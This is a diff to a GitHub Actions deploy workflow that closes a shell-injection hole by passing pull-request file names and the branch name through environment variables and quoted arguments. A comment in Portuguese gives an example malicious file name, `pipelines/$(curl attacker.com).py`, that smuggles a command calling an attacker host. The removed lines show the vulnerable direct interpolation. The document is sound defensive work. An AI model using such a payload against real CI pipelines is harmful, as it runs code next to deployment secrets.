@@ -36,7 +36,7 @@ jobs:
               .map(f => f.filename)
               .filter(f => f.startsWith('pipelines/') && f.endsWith('.py'));
             console.log("Flows alterados:", fileNames.join(' ') || "(nenhum)");
-            core.setOutput("files", fileNames.join(' '));
+            core.setOutput("files_json", JSON.stringify(fileNames));
             core.setOutput("any_changed", fileNames.length > 0 ? 'true' : 'false');
       - name: Checkout
         if: steps.changed-files.outputs.any_changed == 'true'
@@ -52,8 +52,16 @@ jobs:
         env:
           PREFECT_API_URL: https://prefect3.basedosdados.org/api
           PREFECT_API_KEY: ${{ secrets.PREFECT3_AUTH_TOKEN }}
+          # Nomes de arquivo (e branch) vêm do PR — nunca confiáveis o
+          # bastante pra interpolar direto num `run:` (um nome de arquivo
+          # tipo `pipelines/$(curl attacker.com).py` passaria pelo filtro
+          # acima e executaria via command substitution do shell). Só
+          # `env:` + decodificação do JSON em argumentos quotados.
+          BRANCH_NAME: ${{ github.head_ref }}
+          CHANGED_FILES_JSON: ${{ steps.changed-files.outputs.files_json }}
         run: |-
+          mapfile -t files < <(python3 -c "import json, sys; print('\n'.join(json.loads(sys.argv[1])))" "$CHANGED_FILES_JSON")
           uv run .github/workflows/scripts/deploy_flows.py \
             --pool basedosdados-dev \
-            --branch ${{ github.head_ref }} \
-            --changed ${{ steps.changed-files.outputs.files }}
+            --branch "$BRANCH_NAME" \
+            --changed "${files[@]}"
